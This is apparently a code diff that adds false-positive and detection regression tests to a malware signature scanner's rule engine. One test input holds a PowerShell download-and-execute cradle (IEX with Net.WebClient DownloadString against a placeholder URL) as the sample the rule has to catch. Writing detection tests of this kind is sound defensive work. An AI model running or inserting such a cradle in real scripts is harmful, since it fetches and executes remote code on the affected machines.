@@ -17,6 +17,7 @@ from aegis.engine.rules import (
     rule_from_dict,
     rule_stats,
 )
+from aegis.signatures import SignatureStore
 
 
 def rule(**overrides):
@@ -203,6 +204,38 @@ class RuleLoadingTests(unittest.TestCase):
         self.assertEqual(stats["hashes"], 1)
         self.assertEqual(stats["by_severity"]["high"], 1)
         self.assertEqual(stats["by_scope"]["filename"], 1)
+
+
+class BuiltinRuleRegressionTests(unittest.TestCase):
+    """False-positive guards for the shipped signature database."""
+
+    def setUp(self) -> None:
+        self._temp = tempfile.TemporaryDirectory()
+        self.store = SignatureStore(
+            builtin_dir=Path(__file__).resolve().parent.parent / "signatures",
+            user_dir=Path(self._temp.name),
+        )
+
+    def tearDown(self) -> None:
+        self._temp.cleanup()
+
+    def test_downloadfile_symbol_is_not_a_powershell_cradle(self) -> None:
+        context = RuleContext(
+            strings="payload->downloadFile.GetChars()\ndownloadFileCount",
+            filename="AppXDeploymentServer.dll",
+            path=r"C:\Windows\System32\AppXDeploymentServer.dll",
+        )
+        matches = {match.rule_id for match in self.store.evaluate(context)}
+        self.assertNotIn("AEG-CMD-003", matches)
+
+    def test_powershell_script_download_is_detected(self) -> None:
+        context = RuleContext(
+            strings="IEX (New-Object Net.WebClient).DownloadString('http://x')",
+            filename="payload.ps1",
+            path=r"C:\Users\Public\payload.ps1",
+        )
+        matches = {match.rule_id for match in self.store.evaluate(context)}
+        self.assertIn("AEG-CMD-003", matches)
 
 
 if __name__ == "__main__":
